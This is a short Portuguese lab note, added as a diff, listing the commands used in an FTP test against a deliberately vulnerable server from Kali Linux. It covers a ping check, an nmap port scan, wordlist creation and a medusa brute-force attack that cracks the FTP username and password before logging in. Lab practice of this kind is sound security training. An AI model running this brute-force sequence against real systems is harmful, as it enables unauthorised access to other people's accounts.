@@ -1,0 +1,23 @@
+Aqui será informado todos os codigo utilizados em cada um dos testes realizados:
+
+Teste FTP:
+
+Primeiro no servidor vulnerabel de teste foi usando o 'ifconfig' para localizar o ip do alvo de teste
+
+Agora no kali linux:
+
+'ping -c 3 Ip' - Teste de comunicação entre as maquinas.
+
+'nmap sV -p 21,22,80,445,139 IP' - Para localizar portas abertas.
+
+'ftp IP' - para teste de conecção com  a porta:
+
+'echo -e "wordlists" wordlists.txt' - Para criação de usuarios e senhas comuns.
+
+'medusa  -h IP -U wordlist_usuarios.txt -P wordlist_senhas.txt -M ftp -t 6' - usado para quebra de usuario e senha em força bruta apos isso e somente realizar o login com usuario e senha descoberto.
+
+
+
+
+
+
